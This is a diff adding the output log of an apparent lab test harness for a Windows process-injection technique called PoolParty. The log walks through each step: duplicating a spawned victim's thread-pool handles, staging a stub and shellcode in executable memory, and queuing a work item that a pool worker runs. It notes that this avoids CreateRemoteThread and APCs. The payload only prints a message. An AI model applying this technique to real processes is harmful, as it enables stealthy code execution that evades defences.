@@ -1,0 +1,21 @@
+[*] Technique 10: PoolParty (thread-pool TP_DIRECT work-item injection)
+[*] required precondition: target has an active worker factory/thread pool with a waiting worker and a duplicable IoCompletion handle; no CreateRemoteThread or APC
+[+] payload: print_message (397 bytes)
+[+] spawned victim pid=4916 tid=5544 mode=pool
+[*] lab victim precondition: --victim-mode pool creates an active thread pool with one worker, periodic timer and pending wait (test harness only, not a generic real target)
+[*] victim mode=pool: thread pool active with 1 worker, periodic timer and wait
+[+] target pid: 4916 (spawned victim)
+[+] OpenProcess: success (no PROCESS_CREATE_THREAD)
+[+] target handle snapshot: 60 handle(s)
+[+] duplicated TpWorkerFactory handle: target=0x000000000000001c local=0x00000000000000f4
+[+] worker factory: threads min=0 max=768 total=1 waiting=1 start=0x00007ff914dd6a00 start_parameter(TP_POOL)=0x0000016100ea0c50
+[+] TP_POOL.CompletionPort at TP_POOL+0x40 is target handle 0x0000000000000018 (validated IoCompletion)
+[+] duplicated IoCompletion handle: target=0x0000000000000018 local=0x00000000000000f8 granted=0x1f0003
+[+] staged callback stub at 0x0000016100e40000 (37 bytes), shellcode at 0x0000016100e40040 (397 bytes), exec page RX
+[+] remote TP_DIRECT at 0x0000016100e50000 (size=72, callback=0x0000016100e40000), completion marker=0x0000016100e50100
+[+] NtSetIoCompletion: queued TP_DIRECT packet key=0x0000016100e50000 to target worker factory IoCompletion
+[*] waiting up to 5000 ms for a target thread-pool worker to dequeue the packet and call the stub
+MutaGen-ICE
+[+] thread-pool worker ran callback stub: payload returned and wrote completion marker 0x59525450
+[+] verified payload execution; print_message output should appear on target stdout (MutaGen-ICE)
+[+] target process still running after pool callback
